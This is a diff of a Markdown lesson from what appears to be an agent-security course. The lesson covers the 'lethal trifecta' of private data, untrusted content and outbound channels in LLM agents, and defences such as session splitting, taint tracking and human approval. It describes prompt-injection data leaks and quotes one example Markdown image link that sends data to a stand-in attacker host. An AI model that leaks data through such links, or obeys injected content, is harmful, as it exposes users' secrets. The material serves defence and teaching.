@@ -1,7 +1,7 @@
-<!-- asp:meta id=T04 level=101 status=draft last_reviewed=2026-11 template=concept -->
+<!-- asp:meta id=T04 level=101 status=reviewed last_reviewed=2026-11 template=concept -->
 # The lethal trifecta & the agents rule of two
 
-> **ASP-T04** · 🟢 101 · Status: ✍️ Draft · Last reviewed: 2026-11
+> **ASP-T04** · 🟢 101 · Status: ✅ Reviewed · Last reviewed: 2026-11
 
 ## TL;DR
 
@@ -18,7 +18,7 @@ A fire needs **fuel**, **oxygen**, and **heat**. You do not keep a campfire from
 ```mermaid
 flowchart TB
     classDef leg fill:#ffebe9,stroke:#cf222e,color:#82071e
-    classDef bad fill:#24292f,stroke:#000000,color:#ffffff
+    classDef bad fill:#24292f,stroke:#8b949e,color:#ffffff
 
     P["🟪 Leg 1: Private data<br/>(files, DBs, secrets, private repos)"]:::leg
     U["🟥 Leg 2: Untrusted content<br/>(web, inbound email, public issues)"]:::leg
@@ -51,13 +51,13 @@ Every safe single-session design drops at least one of the three legs; if a work
 
 ### Each leg in concrete engineering terms
 
-1. **Private data (`Confidentiality = PRIVATE/SECRET`):** Local files, `.env` keys, private GitHub repositories, CRM records, internal Slack/Confluence, user cookies.
-2. **Untrusted content (`Integrity = UNTRUSTED`):** Inbound emails, third-party GitHub issues/PRs, support tickets, scraped web pages, search results, third-party MCP `tools/list` metadata.
-3. **External communication (`Egress`):** Sending emails, opening public PRs/comments, calling `fetch(url)` with query strings, DNS lookups, **or rendering Markdown images/links in the user's UI** (`A05`, `B01`, [Lab L03](../labs/L03-markdown-image-exfil/README.md)).
+1. **Private data (`Confidentiality = PRIVATE/SECRET` — secrecy level):** Local files, `.env` keys, private GitHub repositories, CRM records, internal Slack/Confluence, user cookies.
+2. **Untrusted content (`Integrity = UNTRUSTED` — trustworthiness level):** Inbound emails, third-party GitHub issues/PRs, support tickets, scraped web pages, search results, third-party `MCP` (Model Context Protocol) `tools/list` metadata.
+3. **External communication (`Egress` — outbound channels):** Sending emails, opening public PRs/comments, calling `fetch(url)` with query strings, DNS lookups, **or rendering Markdown images/links in the user's UI** (`A05`, `B01`, [Lab L03](../labs/L03-markdown-image-exfil/README.md)).
 
 ### Subtle traps that smuggle the 3rd leg back in
 
-- **"We have no HTTP send tool!"** → If the chat UI auto-fetches Markdown images `![](https://attacker/?d=...)` or prefetches links, Leg 3 is still present ([B01](../06-breach-anatomies/B01-echoleak.md), [B11](../06-breach-anatomies/B11-forcedleak.md)).
+- **"We have no HTTP send tool!"** → If the chat UI auto-fetches Markdown images `![](https://attacker/?d=...)` or prefetches links, Leg 3 is still present ([B01](../06-breach-anatomies/B01-echoleak.md), [B11](../06-breach-anatomies/B11-forcedleak.md) — stopped only by strict Content Security Policy [`CSP`] and safe link rendering).
 - **"Our SQL tool is read-only, and we only read support tickets!"** → Writing back a reply to the customer's support ticket *is* Leg 3 ([B04](../06-breach-anatomies/B04-supabase-mcp.md)).
 - **"The model only summarizes public web pages, then later the developer checks `.env`."** → Inside one long-lived session, Leg 2 + Leg 1 accumulate over time across turns ([Lab L04](../labs/L04-lethal-trifecta/README.md)).
 
@@ -65,17 +65,17 @@ Every safe single-session design drops at least one of the three legs; if a work
 
 Under Meta's **Agents Rule of Two**, when a single user workflow needs all three properties, you must separate or gate them structurally:
 
-- **Session splitting / Dual LLM (`D02`, `K06`):** Run untrusted reading inside an isolated session that holds no private credentials and no egress tools.
+- **Session splitting / Dual LLM (`D02`, `K06`):** Run untrusted reading inside an isolated tool-less model instance (**Quarantined LLM**) that holds no private credentials and no egress tools, passing only sanitized outputs to a separate **Privileged LLM**.
 - **Dynamic session tainting (`K13`):** Allow private reads OR untrusted reads in isolation, and lock external egress the moment a single session combines both (this is the fix you implement in [Lab L04](../labs/L04-lethal-trifecta/README.md)!).
 - **Content-bound human approval (`D06`):** Pause before Leg 3 executes and show the user the exact destination and payload, avoiding approval fatigue.
 
 ### Production reality & where monotonic taint breaks
 
-Naive session-wide tainting (`if saw_untrusted: block_all_sinks()`) is intentionally conservative for labs, yet in real multi-turn assistants users routinely summarize an external email (`Leg 2`) and *ten minutes later in the same thread* ask to send an internal report (`Leg 1 + Leg 3`). Keep assistants usable without disabling safety by narrowing taint via **fresh sub-session isolation (`K06`, `D02`)**, **typed schema endorsement (`F17`, extracting an enum/boolean cleanly without arbitrary prose)**, or **content-bound human declassification (`D06`)** rather than lifting session locks silently.
+Naive session-wide **monotonic (one-way sticky)** tainting (`if saw_untrusted: block_all_sinks()`) is intentionally conservative for labs, yet in real multi-turn assistants users routinely summarize an external email (`Leg 2`) and *ten minutes later in the same thread* ask to send an internal report (`Leg 1 + Leg 3`). Keep assistants usable without disabling safety by narrowing taint via **fresh sub-session isolation (`K06`, `D02`)**, **typed schema endorsement (`F17`, extracting a fixed choice or yes/no flag without arbitrary prose)**, or **content-bound human declassification (`D06`)** rather than lifting session locks silently.
 
 ## 🔁 Classic analog · Information Flow Control (Bell-LaPadula & Biba)
 
-The lethal trifecta is a crisp restatement of classic **lattice information-flow control (`F17`)**: combining **low integrity** inputs (untrusted) with **high confidentiality** data (private) creates an illegal **write-down** path unless outbound flows are blocked (`no write down`) or mediated by a trusted declassifier.
+The lethal trifecta is a crisp restatement of classic **lattice information-flow control (`F17`)**: combining **low integrity** inputs (untrusted) with **high confidentiality** data (private) creates an illegal **write-down** path unless outbound flows are blocked (no write down) or mediated by a trusted declassifier.
 
 ## Common misconceptions
 
@@ -110,4 +110,6 @@ Summarizing the inbox uses only `untrusted` data (no external send); sending the
 - [F17 · Information-flow control, made intuitive](../01-security-fundamentals/F17-information-flow-control.md)
 
 ---
-[⬅ Back to Part 3](README.md) · [🏠 Home](../README.md)
+<!-- BEGIN:NAV -->
+[⬅ Prev: T03 · The confused deputy at scale](T03-confused-deputy-at-scale.md) · [📚 Part 3](README.md) · [Next: T05 · Excessive agency & blast radius ➡](T05-excessive-agency-blast-radius.md) · [🏠 Home](../README.md)
+<!-- END:NAV -->
